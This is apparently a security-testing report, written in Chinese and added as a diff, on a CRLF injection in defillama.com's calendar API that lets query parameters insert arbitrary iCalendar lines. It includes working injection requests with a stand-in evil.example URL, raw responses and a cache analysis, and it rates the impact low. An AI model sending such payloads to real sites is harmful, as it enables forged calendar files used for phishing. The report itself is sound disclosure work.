@@ -1,0 +1,54 @@
+# defillama.com /api/dynamic/calendar/{token} — name/value CRLF → iCalendar 行注入
+
+## 入口
+GET https://defillama.com/api/dynamic/calendar/{token}?timestamp=<int>&value=<string>&name=<string>
+无鉴权；token 段（如 uniswap）对输出无影响，URL 由 name 拼接。
+
+## 1. 基线
+GET /api/dynamic/calendar/uniswap?timestamp=1700000000&value=1&name=zqx9 HTTP/2
+Host: defillama.com
+User-Agent: <UA>
+
+HTTP/2 200
+content-type: text/calendar
+content-disposition: attachment; filename="zqx9-unlock.ics"
+
+BEGIN:VCALENDAR
+...
+SUMMARY:zqx9 Token Unlock
+URL;VALUE=URI:https://defillama.com/unlocks/zqx9
+DESCRIPTION:zqx9 Token will unlock ...
+LOCATION:https://defillama.com/unlocks/zqx9
+...
+
+## 2. CRLF 注入
+GET /api/dynamic/calendar/uniswap?timestamp=1700000000&value=1&name=zqx9%0d%0aURL;VALUE=URI:https://evil.example/zqx9%0d%0aX-EVIL:zqx9 HTTP/2
+Host: defillama.com
+User-Agent: <UA>
+
+HTTP/2 200
+content-type: text/calendar
+content-disposition: attachment; filename="zqx9__URL_VALUE=URI:https://evil.example/zqx9__X-EVIL:zqx9-unlock.ics"
+
+响应体（cat -A 原始字节）：
+SUMMARY:zqx9^M
+URL;VALUE=URI:https://evil.example/zqx9^M
+X-EVIL:zqx9 Token Unlock
+DESCRIPTION:zqx9^M
+URL;VALUE=URI:https://evil.example/zqx9^M
+X-EVIL:zqx9 Token will unlock...
+LOCATION:https://defillama.com/unlocks/zqx9^M
+url;value=uri:https://evil.example/zqx9
+
+value 参数同样可注入。可注入任意 ICS 行：ATTENDEE、ORGANIZER、URL;VALUE=URI、X-* 扩展属性、二次 BEGIN:VEVENT（伪造事件/伪造解锁时间）。
+
+## 3. 缓存面
+同一完整 URL（含注入后 query）第二次请求：
+cf-cache-status: HIT, age: 20（首次 MISS）
+换成新 name 值 → 仍 MISS 且返回新内容
+=> cache key 包含 query 串，注入仅影响验证者自己构造的那条 URL，无法跨 query 命中普通用户的正常请求。
+
+## 结论与边界
+- 成立点：查询参数 → text/calendar 正文（及 filename）无 CR/LF 过滤，属输出编码缺失（content-injection / query parameter 未校验）。
+- 不成立点：Content-Type=text/calendar + content-disposition: attachment，浏览器不按同源 HTML/JS 解析，无法盗 Cookie、无 DOM XSS，不构成本轮任务书里的"会话劫持"。
+- 真实危害：伪造的日历文件（伪造 Token Unlock 事件标题/描述、指向第三方的 URL 字段）用于钓鱼或恶意订阅，定级 low。
